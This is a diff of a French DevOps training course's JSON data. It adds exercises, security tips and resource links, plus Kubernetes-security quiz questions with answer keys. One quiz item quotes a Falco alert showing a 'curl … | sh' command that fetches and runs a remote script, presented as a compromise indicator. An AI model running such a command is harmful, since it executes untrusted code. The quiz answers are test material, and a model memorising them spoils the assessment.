+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/gestion-de-configuration/ansible/decouvrir/"
+            },
+            {
+              "type": "lab",
+              "titre": "Ansible en pratique",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/ansible"
+            }
+          ]
         },
         {
           "id": "ans-playbooks",
@@ -2487,8 +4184,37 @@
               "legende": "Un playbook avec template et handler",
               "code": "- hosts: web\n  become: true\n  vars:\n    port_http: 80\n  tasks:\n    - name: Installer nginx\n      ansible.builtin.apt: { name: nginx, state: present }\n    - name: Déployer la configuration\n      ansible.builtin.template: { src: site.conf.j2, dest: /etc/nginx/conf.d/site.conf }\n      notify: Recharger nginx\n  handlers:\n    - name: Recharger nginx\n      ansible.builtin.service: { name: nginx, state: reloaded }"
             },
-            "a_retenir": "Une tâche = un module = un état voulu. Les handlers évitent les redémarrages inutiles ; les rôles évitent de tout réécrire."
-          }
+            "a_retenir": "Une tâche = un module = un état voulu. Les handlers évitent les redémarrages inutiles ; les rôles évitent de tout réécrire.",
+            "a_reproduire": [
+              "Écris un playbook qui installe nginx et dépose une page d'accueil depuis un template.",
+              "Ajoute un handler qui ne redémarre nginx que si la configuration a changé.",
+              "Chiffre un mot de passe avec ansible-vault et utilise-le dans le playbook."
+            ],
+            "securite": {
+              "texte": "Les secrets d'un playbook vont dans Ansible Vault ou un gestionnaire de secrets, jamais en clair dans Git. Ajoute no_log: true aux tâches qui manipulent des mots de passe.",
+              "codex": "ansible-vault"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Ansible : débutant et plus",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWqddRFKoOkPpGTim56pj5H6"
+            },
+            {
+              "type": "cours",
+              "titre": "Écrire du code Ansible",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/infra-as-code/gestion-de-configuration/ansible/ecrire-code/"
+            },
+            {
+              "type": "lab",
+              "titre": "Ansible en pratique",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/ansible"
+            }
+          ]
         }
       ]
     },
@@ -2559,8 +4285,43 @@
               "legende": "Quel signal pour quelle question ?",
               "code": "Le service est-il lent depuis ce matin ?   → métriques (latence)\nPourquoi cette requête a-t-elle échoué ?   → logs\nQuel service ralentit la page de commande ? → traces"
             },
-            "a_retenir": "Les métriques disent qu'il y a un problème, les traces où il se trouve, les logs pourquoi."
-          }
+            "a_retenir": "Les métriques disent qu'il y a un problème, les traces où il se trouve, les logs pourquoi.",
+            "a_reproduire": [
+              "Pour une application que tu connais, écris une métrique, un log et une trace utiles.",
+              "Applique la méthode RED à son point d'entrée principal : requêtes, erreurs, durée.",
+              "Applique USE au serveur qui l'héberge : utilisation, saturation, erreurs."
+            ],
+            "securite": {
+              "texte": "Les logs servent aussi à détecter les attaques : connexions refusées, pics de 401 ou 403. Mais ils ne doivent contenir ni mot de passe, ni jeton, ni donnée personnelle inutile.",
+              "codex": "observabilite"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Prometheus et Grafana",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWo3_2pj5Jflqwla62P5OI8n"
+            },
+            {
+              "type": "cours",
+              "titre": "Les fondamentaux de l’observabilité",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/observabilite/fondamentaux/"
+            },
+            {
+              "type": "cours",
+              "titre": "Observabilité ou monitoring",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/observabilite/fondamentaux/observabilite-vs-monitoring/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Grafana Labs",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/grafana-labs"
+            }
+          ]
         },
         {
           "id": "obs-prometheus",
@@ -2608,8 +4369,49 @@
               "legende": "Trois requêtes PromQL utiles",
               "code": "# débit de requêtes par seconde\nsum(rate(http_requests_total[5m]))\n\n# part des erreurs 5xx\nsum(rate(http_requests_total{status=~\"5..\"}[5m])) / sum(rate(http_requests_total[5m]))\n\n# latence au 95e percentile\nhistogram_quantile(0.95, sum by (le) (rate(http_request_duration_seconds_bucket[5m])))"
             },
-            "a_retenir": "Prometheus tire (pull) les métriques. Sur un counter, on utilise toujours rate()."
-          }
+            "a_retenir": "Prometheus tire (pull) les métriques. Sur un counter, on utilise toujours rate().",
+            "a_reproduire": [
+              "Lance Prometheus et node_exporter, puis ouvre la page /metrics de l'exporter.",
+              "Écris une requête rate() sur un counter et affiche-la en graphique.",
+              "Arrête l'exporter et observe la métrique up passer à 0."
+            ],
+            "securite": {
+              "texte": "La page /metrics peut révéler des informations internes (versions, noms d'hôtes) : ne l'expose pas sur Internet. Protège aussi l'interface de Prometheus par une authentification.",
+              "codex": "prometheus"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Prometheus et Grafana",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWo3_2pj5Jflqwla62P5OI8n"
+            },
+            {
+              "type": "video",
+              "titre": "How Prometheus Monitoring works (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=h4Sl21AKiDg"
+            },
+            {
+              "type": "cours",
+              "titre": "Prometheus",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/outils/observabilite/metriques/prometheus/"
+            },
+            {
+              "type": "cours",
+              "titre": "PromQL",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/outils/observabilite/metriques/prometheus/promql/"
+            },
+            {
+              "type": "lab",
+              "titre": "Prometheus pas à pas",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/dineshppatil/course/prometheus"
+            }
+          ]
         },
         {
           "id": "obs-grafana",
@@ -2656,8 +4458,49 @@
               "legende": "Une règle d'alerte Prometheus",
               "code": "groups:\n  - name: api\n    rules:\n      - alert: TauxErreursEleve\n        expr: sum(rate(http_requests_total{status=~\"5..\"}[5m])) / sum(rate(http_requests_total[5m])) > 0.05\n        for: 10m\n        labels: { severity: critical }\n        annotations:\n          summary: \"Plus de 5 % d'erreurs sur l'API\"\n          runbook: \"https://wiki.exemple.fr/runbooks/api-erreurs\""
             },
-            "a_retenir": "Une bonne alerte est rare, actionnable et liée à l'impact utilisateur. Le for: évite d'être réveillé par un pic d'une minute."
-          }
+            "a_retenir": "Une bonne alerte est rare, actionnable et liée à l'impact utilisateur. Le for: évite d'être réveillé par un pic d'une minute.",
+            "a_reproduire": [
+              "Branche Grafana sur Prometheus et crée un tableau de bord avec trois panneaux RED.",
+              "Écris une règle d'alerte avec une durée for: 5m.",
+              "Déclenche l'alerte en arrêtant le service et vérifie qu'elle arrive."
+            ],
+            "securite": {
+              "texte": "Une alerte de sécurité suit les mêmes règles : utile, actionnable, avec un runbook. Les comptes Grafana ont des droits : la plupart des gens n'ont besoin que de la lecture.",
+              "codex": "alerte"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Prometheus et Grafana",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWo3_2pj5Jflqwla62P5OI8n"
+            },
+            {
+              "type": "video",
+              "titre": "Kubernetes monitoring",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWone1P0HsKd_nXZbQe2U1lS"
+            },
+            {
+              "type": "cours",
+              "titre": "Tableaux de bord",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/observabilite/pratiques/dashboards/"
+            },
+            {
+              "type": "cours",
+              "titre": "Alerting",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/observabilite/pratiques/alerting/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Grafana Labs",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/grafana-labs"
+            }
+          ]
         },
         {
           "id": "obs-logs-traces",
@@ -2704,8 +4547,43 @@
               "legende": "Interroger les logs avec LogQL",
               "code": "{namespace=\"prod\", app=\"api\"} |= \"error\"\n{app=\"api\"} | json | status >= 500 | line_format \"{{.request_id}} {{.message}}\"\nsum by (app) (rate({namespace=\"prod\"} |= \"error\" [5m]))"
             },
-            "a_retenir": "Peu de labels, des logs structurés et un identifiant de requête partagé entre logs et traces : c'est ce qui permet de passer d'un signal à l'autre."
-          }
+            "a_retenir": "Peu de labels, des logs structurés et un identifiant de requête partagé entre logs et traces : c'est ce qui permet de passer d'un signal à l'autre.",
+            "a_reproduire": [
+              "Envoie les logs d'un conteneur dans Loki et filtre-les avec une requête LogQL.",
+              "Passe une application en logs JSON et filtre sur un champ.",
+              "Suis une requête dans une trace et repère le span le plus lent."
+            ],
+            "securite": {
+              "texte": "Les logs sont des données sensibles : masque les jetons et données personnelles à la source, limite qui peut les lire et fixe une durée de conservation.",
+              "codex": "loki"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "Loki pour débuter",
+              "source": "Xavki",
+              "url": "https://www.youtube.com/playlist?list=PLn6POgpklwWoZQU_R_BfH8n8JsSPBqqN5"
+            },
+            {
+              "type": "cours",
+              "titre": "Loki",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/outils/observabilite/logs/loki/"
+            },
+            {
+              "type": "cours",
+              "titre": "OpenTelemetry",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/observabilite/fondamentaux/opentelemetry/"
+            },
+            {
+              "type": "lab",
+              "titre": "Scénarios Grafana Labs",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/grafana-labs"
+            }
+          ]
         }
       ]
     },
@@ -2775,8 +4653,43 @@
               "legende": "Un SLO et son budget",
               "code": "SLI   : requêtes HTTP réussies (non 5xx) / requêtes totales\nSLO   : 99,9 % sur 30 jours glissants\nBudget: 0,1 % → environ 43 min d'indisponibilité par mois\nRègle : budget épuisé → gel des nouveautés, priorité à la fiabilité"
             },
-            "a_retenir": "100 % n'est jamais l'objectif : le budget d'erreur rend explicite le compromis entre vitesse et stabilité."
-          }
+            "a_retenir": "100 % n'est jamais l'objectif : le budget d'erreur rend explicite le compromis entre vitesse et stabilité.",
+            "a_reproduire": [
+              "Choisis un service et écris un SLI de disponibilité mesurable.",
+              "Fixe un SLO et calcule le budget d'erreur sur 30 jours en minutes.",
+              "Liste trois tâches répétitives (toil) que tu pourrais automatiser."
+            ],
+            "securite": {
+              "texte": "La sécurité a aussi ses objectifs : par exemple corriger les failles critiques en moins de 7 jours. Un budget d'erreur épuisé est un bon moment pour traiter la dette de sécurité.",
+              "codex": "slo"
+            }
+          },
+          "ressources": [
+            {
+              "type": "video",
+              "titre": "What is DevOps? DevOps vs SRE (en anglais)",
+              "source": "TechWorld with Nana",
+              "url": "https://www.youtube.com/watch?v=0yWAtQ6wYNM"
+            },
+            {
+              "type": "cours",
+              "titre": "Le SRE",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/sre/"
+            },
+            {
+              "type": "cours",
+              "titre": "SLO, SLI et budget d’erreur",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/slo-sli-error-budget/"
+            },
+            {
+              "type": "doc",
+              "titre": "Le livre SRE de Google",
+              "source": "sre.google",
+              "url": "https://sre.google/sre-book/table-of-contents/"
+            }
+          ]
         },
         {
           "id": "sre-plateforme",
@@ -2823,8 +4736,43 @@
               "legende": "Ce qu'un golden path peut fournir",
               "code": "nouveau-service mon-api --langage python\n  → dépôt avec Dockerfile, tests et .gitlab-ci.yml\n  → pipeline : build, scan, déploiement en review app\n  → tableau de bord et alertes RED préconfigurés\n  → secrets dans le coffre, droits minimaux"
             },
-            "a_retenir": "Une bonne plateforme rend le bon chemin plus facile que le mauvais. Elle se construit avec ses utilisateurs, pas pour eux."
-          }
+            "a_retenir": "Une bonne plateforme rend le bon chemin plus facile que le mauvais. Elle se construit avec ses utilisateurs, pas pour eux.",
+            "a_reproduire": [
+              "Liste ce qu'une nouvelle équipe doit faire pour mettre un service en production chez toi ou dans un projet connu.",
+              "Repère ce qui pourrait être fourni en libre-service par une plateforme.",
+              "Décris un golden path pour un service web : modèle de dépôt, pipeline, déploiement, supervision."
+            ],
+            "securite": {
+              "texte": "La plateforme est le meilleur endroit pour la sécurité par défaut : images de base durcies, scans dans le pipeline modèle, secrets gérés, politiques Kyverno. Le bon chemin devient le chemin sûr.",
+              "codex": "platform-engineering"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Le SRE",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/sre/"
+            },
+            {
+              "type": "cours",
+              "titre": "Sécurité dès la conception",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/securite-by-design/"
+            },
+            {
+              "type": "cours",
+              "titre": "Shift left",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/shift-left/"
+            },
+            {
+              "type": "video",
+              "titre": "Conférences KubeCon et retours d’expérience (en anglais)",
+              "source": "CNCF",
+              "url": "https://www.youtube.com/@cncf/videos"
+            }
+          ]
         },
         {
           "id": "sre-depannage",
@@ -2872,8 +4820,43 @@
               "legende": "Les premières minutes d'un incident",
               "code": "1. Confirmer l'impact : qui est touché, depuis quand ?\n2. Désigner un coordinateur et ouvrir un canal dédié\n3. Regarder ce qui a changé (déploiement, configuration, trafic)\n4. Atténuer : rollback, bascule, désactivation d'une fonctionnalité\n5. Noter la chronologie, puis planifier le post-mortem"
             },
-            "a_retenir": "Atténuer avant de comprendre, une seule modification à la fois, et tout noter. Le dernier changement est le premier suspect."
-          }
+            "a_retenir": "Atténuer avant de comprendre, une seule modification à la fois, et tout noter. Le dernier changement est le premier suspect.",
+            "a_reproduire": [
+              "Fais un scénario de panne dans le lab « What could possibly have gone wrong? » en notant chaque action et son heure.",
+              "Écris le runbook court de la panne que tu viens de réparer.",
+              "Rédige les trois messages de communication : début, point d'étape, fin d'incident."
+            ],
+            "securite": {
+              "texte": "Un incident peut être une attaque : comportement inhabituel, compte inconnu, trafic sortant étrange. Dans le doute, préserve les preuves (logs, état) avant de tout redémarrer, et préviens l'équipe sécurité.",
+              "codex": "incident"
+            }
+          },
+          "ressources": [
+            {
+              "type": "cours",
+              "titre": "Méthode de diagnostic",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/admin-serveurs/linux/depanner/methode-diagnostic/"
+            },
+            {
+              "type": "cours",
+              "titre": "Runbooks et incidents",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/observabilite/pratiques/runbooks-incident/"
+            },
+            {
+              "type": "cours",
+              "titre": "Astreintes",
+              "source": "Stéphane Robert",
+              "url": "https://www.stephane-robert.info/docs/devops/fondamentaux/on-call-astreintes/"
+            },
+            {
+              "type": "lab",
+              "titre": "What could possibly have gone wrong? Pannes à réparer",
+              "source": "Killercoda",
+              "url": "https://killercoda.com/k8s-what-could-possibly-have-gone-wrong"
+            }
+          ]
         }
       ]
     }
@@ -31730,6 +33713,542 @@
         "devops",
         "dora-metriques"
       ]
+    },
+    {
+      "id": "q-k8ssec-001",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "debutant",
+      "enonce": "À quoi sert le RBAC dans Kubernetes ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Répartir les pods sur les nœuds"
+        },
+        {
+          "id": "b",
+          "texte": "Décider qui peut faire quelles actions sur quelles ressources"
+        },
+        {
+          "id": "c",
+          "texte": "Chiffrer le trafic entre pods"
+        },
+        {
+          "id": "d",
+          "texte": "Sauvegarder etcd"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Un Role liste des verbes sur des ressources, un RoleBinding le donne à un utilisateur ou un compte de service.",
+      "explication_erreur": "Le placement, le chiffrement et la sauvegarde sont d'autres sujets.",
+      "termes_lexique": [
+        "rbac"
+      ]
+    },
+    {
+      "id": "q-k8ssec-002",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "debutant",
+      "enonce": "Sans aucune NetworkPolicy dans un namespace, quel trafic est autorisé entre les pods ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Aucun"
+        },
+        {
+          "id": "b",
+          "texte": "Seulement le trafic HTTPS"
+        },
+        {
+          "id": "c",
+          "texte": "Tout : chaque pod peut joindre tous les autres"
+        },
+        {
+          "id": "d",
+          "texte": "Seulement entre pods d'un même Deployment"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Kubernetes est ouvert par défaut. C'est pour ça qu'on commence souvent par une politique « tout refuser ».",
+      "explication_erreur": "Il n'y a aucun filtrage implicite par protocole ou par Deployment.",
+      "termes_lexique": [
+        "networkpolicy"
+      ]
+    },
+    {
+      "id": "q-k8ssec-003",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "debutant",
+      "enonce": "Quel outil sert à détecter un comportement suspect dans un conteneur en cours d'exécution ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Trivy"
+        },
+        {
+          "id": "b",
+          "texte": "kube-bench"
+        },
+        {
+          "id": "c",
+          "texte": "Helm"
+        },
+        {
+          "id": "d",
+          "texte": "Falco"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Falco observe les appels système et alerte, par exemple, quand un shell s'ouvre dans un conteneur.",
+      "explication_erreur": "Trivy scanne avant le déploiement, kube-bench audite la configuration, Helm installe des applications.",
+      "termes_lexique": [
+        "falco"
+      ]
+    },
+    {
+      "id": "q-k8ssec-004",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "debutant",
+      "enonce": "Que signifie runAsNonRoot: true dans le securityContext d'un pod ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le conteneur refuse de démarrer s'il doit tourner en root"
+        },
+        {
+          "id": "b",
+          "texte": "Le pod n'a plus accès au réseau"
+        },
+        {
+          "id": "c",
+          "texte": "Le pod ne peut plus lire ses fichiers"
+        },
+        {
+          "id": "d",
+          "texte": "Le pod tourne sur un nœud sans root"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Le kubelet vérifie l'utilisateur au démarrage : une image qui tourne en root est refusée.",
+      "explication_erreur": "Ce champ ne touche ni au réseau, ni aux fichiers, ni au choix du nœud.",
+      "termes_lexique": [
+        "pod-security"
+      ]
+    },
+    {
+      "id": "q-k8ssec-005",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "debutant",
+      "enonce": "Ce que vérifie kube-bench :",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Les failles des images"
+        },
+        {
+          "id": "b",
+          "texte": "La configuration du cluster selon les recommandations CIS"
+        },
+        {
+          "id": "c",
+          "texte": "Le trafic entre les pods"
+        },
+        {
+          "id": "d",
+          "texte": "La syntaxe des charts Helm"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "kube-bench contrôle les options du plan de contrôle et des nœuds, point par point.",
+      "explication_erreur": "Les images, c'est Trivy ; le trafic, les NetworkPolicy ; Helm a son propre lint.",
+      "termes_lexique": [
+        "kube-bench"
+      ]
+    },
+    {
+      "id": "q-k8ssec-006",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "intermediaire",
+      "enonce": "Que révèle cette commande sur le compte de service du pipeline ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "$ kubectl auth can-i --list --as system:serviceaccount:ci:deployer -n prod\nResources   Verbs\n*.*         [*]"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Il n'a aucun droit"
+        },
+        {
+          "id": "b",
+          "texte": "Il peut seulement lire les pods"
+        },
+        {
+          "id": "c",
+          "texte": "Il a tous les droits sur toutes les ressources : il faut le limiter aux actions de déploiement"
+        },
+        {
+          "id": "d",
+          "texte": "La commande a échoué"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "*.* avec [*] équivaut à cluster-admin sur ce namespace. Un compte de déploiement a besoin de quelques verbes sur quelques ressources.",
+      "explication_erreur": "La sortie est lisible et liste bien des droits : tous.",
+      "termes_lexique": [
+        "rbac",
+        "moindre-privilege"
+      ]
+    },
+    {
+      "id": "q-k8ssec-007",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "intermediaire",
+      "enonce": "Que fait cette NetworkPolicy ?",
+      "extrait": {
+        "langage": "yaml",
+        "code": "apiVersion: networking.k8s.io/v1\nkind: NetworkPolicy\nmetadata: { name: db, namespace: shop }\nspec:\n  podSelector: { matchLabels: { app: db } }\n  ingress:\n    - from: [{ podSelector: { matchLabels: { app: api } } }]\n      ports: [{ port: 5432 }]"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Elle bloque tout le trafic du namespace"
+        },
+        {
+          "id": "b",
+          "texte": "La base ne peut plus sortir sur Internet"
+        },
+        {
+          "id": "c",
+          "texte": "Tous les pods du cluster peuvent joindre la base"
+        },
+        {
+          "id": "d",
+          "texte": "Seuls les pods app=api du namespace peuvent joindre la base, sur le port 5432"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Elle sélectionne les pods app=db et n'autorise en entrée que app=api sur 5432. Le reste du trafic entrant vers la base est refusé.",
+      "explication_erreur": "Elle ne vise que les pods de la base et seulement le trafic entrant : la sortie n'est pas concernée.",
+      "termes_lexique": [
+        "networkpolicy"
+      ]
+    },
+    {
+      "id": "q-k8ssec-008",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi ce pod est-il refusé ?",
+      "extrait": {
+        "langage": "log",
+        "code": "Error from server (Forbidden): pods \"debug\" is forbidden: violates PodSecurity \"restricted:latest\":\nallowPrivilegeEscalation != false, unrestricted capabilities, runAsNonRoot != true"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le namespace impose le niveau restricted et le pod n'est pas durci"
+        },
+        {
+          "id": "b",
+          "texte": "Le nom debug est réservé"
+        },
+        {
+          "id": "c",
+          "texte": "Le cluster manque de mémoire"
+        },
+        {
+          "id": "d",
+          "texte": "L'image n'existe pas"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Il faut ajouter allowPrivilegeEscalation: false, capabilities drop ALL et runAsNonRoot: true au securityContext.",
+      "explication_erreur": "Le message cite précisément Pod Security et les champs manquants, pas une ressource ou une image.",
+      "termes_lexique": [
+        "pod-security"
+      ]
+    },
+    {
+      "id": "q-k8ssec-009",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "intermediaire",
+      "enonce": "Que signale Falco ?",
+      "extrait": {
+        "langage": "log",
+        "code": "14:02:11 Warning Terminal shell in container (user=root user_loginuid=-1 k8s.ns=shop k8s.pod=api-7d9f container=api\nshell=sh parent=runc cmdline=sh -c curl http://203.0.113.9/x.sh | sh)"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Le pod a redémarré normalement"
+        },
+        {
+          "id": "b",
+          "texte": "Quelqu'un a ouvert un shell dans le conteneur api et télécharge un script : il faut isoler le pod et enquêter"
+        },
+        {
+          "id": "c",
+          "texte": "La probe a échoué"
+        },
+        {
+          "id": "d",
+          "texte": "Une mise à jour de l'image est disponible"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Un shell interactif qui télécharge et exécute un script est un signe classique de compromission. Préserve les preuves avant de supprimer le pod.",
+      "explication_erreur": "Il ne s'agit ni d'un redémarrage, ni d'une probe, ni d'une mise à jour : c'est une activité dans le conteneur.",
+      "termes_lexique": [
+        "falco",
+        "incident"
+      ]
+    },
+    {
+      "id": "q-k8ssec-010",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "intermediaire",
+      "enonce": "Kyverno refuse ce déploiement. Que faut-il corriger ?",
+      "extrait": {
+        "langage": "log",
+        "code": "Error from server: admission webhook \"validate.kyverno.svc\" denied the request:\npolicy Deployment/shop/api for resource violation:\ndisallow-latest-tag:\n  require-image-tag: 'An image tag is required and :latest is not allowed'"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Supprimer Kyverno"
+        },
+        {
+          "id": "b",
+          "texte": "Renommer le Deployment"
+        },
+        {
+          "id": "c",
+          "texte": "Utiliser une image avec une étiquette précise ou un digest, pas :latest"
+        },
+        {
+          "id": "d",
+          "texte": "Ajouter un replica"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "La politique exige une version identifiable, pour savoir exactement ce qui tourne et pouvoir revenir en arrière.",
+      "explication_erreur": "Contourner la politique ou changer le nom ne règle pas le problème signalé : l'étiquette de l'image.",
+      "termes_lexique": [
+        "kyverno"
+      ]
+    },
+    {
+      "id": "q-k8ssec-011",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "intermediaire",
+      "enonce": "Pourquoi poser automountServiceAccountToken: false sur un pod qui n'appelle pas l'API Kubernetes ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Pour accélérer le démarrage"
+        },
+        {
+          "id": "b",
+          "texte": "Pour économiser de la mémoire"
+        },
+        {
+          "id": "c",
+          "texte": "Pour que le pod ne soit plus visible avec kubectl"
+        },
+        {
+          "id": "d",
+          "texte": "Pour qu'un attaquant qui prend le conteneur ne trouve pas de jeton pour parler à l'API"
+        }
+      ],
+      "reponse_correcte": "d",
+      "explication_correcte": "Par défaut, un jeton est monté dans chaque pod. S'il ne sert pas, c'est un accès gratuit offert à l'attaquant.",
+      "explication_erreur": "L'effet sur les performances est négligeable et le pod reste visible.",
+      "termes_lexique": [
+        "rbac",
+        "moindre-privilege"
+      ]
+    },
+    {
+      "id": "q-k8ssec-012",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "avance",
+      "enonce": "Après avoir appliqué une politique « tout refuser », les pods ne résolvent plus aucun nom. Que manque-t-il ?",
+      "extrait": {
+        "langage": "yaml",
+        "code": "spec:\n  podSelector: {}\n  policyTypes: [Ingress, Egress]\n# aucune règle egress"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Une règle egress qui autorise le DNS (port 53 UDP et TCP) vers kube-dns"
+        },
+        {
+          "id": "b",
+          "texte": "Une règle ingress vers l'API server"
+        },
+        {
+          "id": "c",
+          "texte": "Un Service de type LoadBalancer"
+        },
+        {
+          "id": "d",
+          "texte": "Un redémarrage de CoreDNS"
+        }
+      ],
+      "reponse_correcte": "a",
+      "explication_correcte": "Bloquer toute sortie bloque aussi le DNS. On ouvre donc d'abord le port 53 vers kube-system, puis les flux métier un par un.",
+      "explication_erreur": "CoreDNS fonctionne : ce sont les requêtes des pods vers lui qui sont refusées.",
+      "termes_lexique": [
+        "networkpolicy",
+        "dns"
+      ]
+    },
+    {
+      "id": "q-k8ssec-013",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "avance",
+      "enonce": "Que faut-il traiter en premier dans ce rapport kube-bench ?",
+      "extrait": {
+        "langage": "sortie",
+        "code": "[FAIL] 1.2.1 Ensure that the --anonymous-auth argument is set to false\n[WARN] 1.2.12 Ensure that the admission control plugin AlwaysPullImages is set\n[PASS] 1.2.16 Ensure that the --profiling argument is set to false\n[FAIL] 4.2.6 Ensure that the --protect-kernel-defaults argument is set to true"
+      },
+      "choix": [
+        {
+          "id": "a",
+          "texte": "1.2.16, déjà conforme"
+        },
+        {
+          "id": "b",
+          "texte": "1.2.1 : l'API server accepte des requêtes anonymes"
+        },
+        {
+          "id": "c",
+          "texte": "1.2.12, qui n'est qu'un avertissement"
+        },
+        {
+          "id": "d",
+          "texte": "Tout corriger en même temps sans lire"
+        }
+      ],
+      "reponse_correcte": "b",
+      "explication_correcte": "Un accès anonyme à l'API est le risque le plus direct. Les autres points se traitent ensuite, par ordre de risque.",
+      "explication_erreur": "Un point PASS n'a rien à corriger, et un WARN passe après un FAIL exposé.",
+      "termes_lexique": [
+        "kube-bench"
+      ]
+    },
+    {
+      "id": "q-k8ssec-014",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "avance",
+      "enonce": "Un attaquant a pris le contrôle d'un pod. Quel réglage limite le plus ce qu'il peut faire ensuite dans le cluster ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Plus de réplicas"
+        },
+        {
+          "id": "b",
+          "texte": "Une probe liveness plus fréquente"
+        },
+        {
+          "id": "c",
+          "texte": "Un ServiceAccount sans droits RBAC et sans jeton monté, avec des NetworkPolicy restrictives"
+        },
+        {
+          "id": "d",
+          "texte": "Un Ingress avec TLS"
+        }
+      ],
+      "reponse_correcte": "c",
+      "explication_correcte": "Sans jeton ni droits, il ne peut pas parler à l'API ; avec un réseau fermé, il ne peut pas rebondir vers d'autres pods.",
+      "explication_erreur": "Les réplicas, probes et TLS ne limitent pas un attaquant déjà dans le pod.",
+      "termes_lexique": [
+        "rbac",
+        "networkpolicy"
+      ]
+    },
+    {
+      "id": "q-k8ssec-015",
+      "module_id": "kubernetes",
+      "sous_module_id": "k8s-securite",
+      "difficulte": "avance",
+      "enonce": "Dans quel ordre placer ces contrôles, du build à la production ?",
+      "choix": [
+        {
+          "id": "a",
+          "texte": "Falco dans le pipeline, Trivy à l'exécution, Kyverno à la fin"
+        },
+        {
+          "id": "b",
+          "texte": "Kyverno dans le pipeline seulement, rien ensuite"
+        },
+        {
+          "id": "c",
+          "texte": "Tout à l'exécution, rien avant"
+        },
+        {
